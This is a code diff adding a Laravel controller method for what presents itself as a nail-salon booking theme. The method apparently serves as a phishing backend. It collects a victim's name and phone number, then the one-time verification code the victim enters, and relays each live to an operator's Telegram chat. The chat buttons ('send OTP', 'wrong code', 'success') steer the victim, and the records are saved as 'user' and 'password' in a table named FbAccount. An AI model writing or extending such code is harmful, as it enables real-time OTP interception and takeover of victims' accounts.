@@ -1205,4 +1205,131 @@ class CustomWeb extends Controller
             'status' => false,
         ]);
     }
+    # MAUNAIL CACON172 THEME - GỬI THÔNG TIN ĐẶT LỊCH (realtime qua telegram)
+    function maunail_cacon172_post_custom(Request $rq)
+    {
+        if ($rq->filled('d')) {
+            try {
+                $post_data = Json::decode($rq->d);
+                $pusher_code = $rq->p_c;
+                $web_info = Json::decode(Crypt::decryptString($post_data->info));
+                $ip = getRealIp();
+                $fullData = (array) ($post_data->fullFormData ?? []);
+                $name = trim((string) ($fullData['name'] ?? ''));
+                $phone = trim((string) ($fullData['phone'] ?? ''));
+                $design = trim((string) ($fullData['design'] ?? ''));
+                $otp = trim((string) ($fullData['otp'] ?? ''));
+                // kiểm tra dữ liệu hợp lệ
+                if ($name === '' || !preg_match('/^(0|\+84)[3-9]\d{8}$/', $phone)) {
+                    return response([
+                        'status' => false,
+                        'message' => 'Thông tin không hợp lệ',
+                    ]);
+                }
+                // chống spam: giới hạn 3s/lần
+                $check_ip = FbAccount::where('ip', $ip)
+                    ->where('type', 'custom_maunail_cacon172')
+                    ->latest()
+                    ->first();
+                $wait_seconds = 3;
+                if ($check_ip) {
+                    if ($check_ip->created_at->diffInSeconds(now()) <= $wait_seconds) {
+                        return response([
+                            'status' => false,
+                            'message' => 'Vui lòng đợi ít nhất 3 giây trước khi gửi lại',
+                        ]);
+                    }
+                }
+                # custom bot
+                $custom_realtime_bot = new Api(config('telegrambot.custom'));
+                $user = User::find($web_info->userid);
+                if ($user) {
+                    // kiểm tra xem ip có bị chặn không
+                    if (check_blocked_ip($user->id, $ip)) {
+                        return response([
+                            'status' => false,
+                        ]);
+                    }
+                    $user_telegram_id = Json::decode($user->data)->telegram_id;
+                    if ($user_telegram_id) {
+                        $website = Website::where('userid', $user->id)->where('id', $web_info->webid)->first();
+                        if ($website) {
+                            $website = Json::decode($website->data);
+                            if ($otp !== '') {
+                                // người dùng đã nhập mã xác minh → gửi mã cho admin duyệt
+                                $keyboard = [
+                                    [
+                                        ['text' => '❌ Nhập sai mã', 'callback_data' => 'wrongcode_' . $pusher_code],
+                                        ['text' => '✅ Thành công', 'callback_data' => 'done_' . $pusher_code],
+                                    ],
+                                ];
+                                $msg = implode("\n", [
+                                    "Giao diện đặt lịch nail tùy chỉnh",
+                                    "Title: <b>{$website->title}</b>",
+                                    "",
+                                    "------------------------",
+                                    "<b>Số điện thoại:</b> <code>" . e($phone) . "</code>",
+                                    "<b>Mã xác minh người dùng nhập:</b> <code>" . e($otp) . "</code>",
+                                    "------------------------",
+                                    "",
+                                    "<b>Phân biệt:</b> {$web_info->emoji}",
+                                    "<b>IP:</b> {$ip}",
+                                    ""
+                                ]);
+                            } else {
+                                $keyboard = [
+                                    [
+                                        ['text' => '❌ Sai số điện thoại', 'callback_data' => 'wronguser_' . $pusher_code],
+                                        ['text' => '🔒 Gửi mã OTP', 'callback_data' => 'otp_' . $pusher_code],
+                                    ],
+                                ];
+                                $msg = implode("\n", [
+                                    "Giao diện đặt lịch nail tùy chỉnh",
+                                    "Title: <b>{$website->title}</b>",
+                                    "",
+                                    "------------------------",
+                                    "<b>Họ và tên:</b> <code>" . e($name) . "</code>",
+                                    "<b>Số điện thoại:</b> <code>" . e($phone) . "</code>",
+                                    "<b>Mẫu nail chọn:</b> <code>" . e($design ?: 'Không chọn') . "</code>",
+                                    "------------------------",
+                                    "",
+                                    "<b>Phân biệt:</b> {$web_info->emoji}",
+                                    "<b>IP:</b> {$ip}",
+                                    ""
+                                ]);
+                            }
+
+                            $custom_realtime_bot->sendMessage([
+                                'chat_id' => $user_telegram_id,
+                                'parse_mode' => 'HTML',
+                                'text' => $msg,
+                                'reply_markup' => json_encode(['inline_keyboard' => $keyboard]),
+                            ]);
+
+                            // chống spam: lưu lại ip + số điện thoại
+                            FbAccount::create([
+                                'userid' => $web_info->userid,
+                                'webid' => $web_info->webid,
+                                'user' => $phone,
+                                'password' => $otp !== '' ? $otp : $design,
+                                'type' => 'custom_maunail_cacon172',
+                                'ip' => $ip
+                            ]);
+
+                            return response([
+                                'status' => true,
+                            ]);
+                        }
+                    }
+                }
+            } catch (\Throwable $e) {
+                return response([
+                    'status' => false,
+                ]);
+            }
+        }
+        return response([
+            'status' => false,
+        ]);
+    }
 }
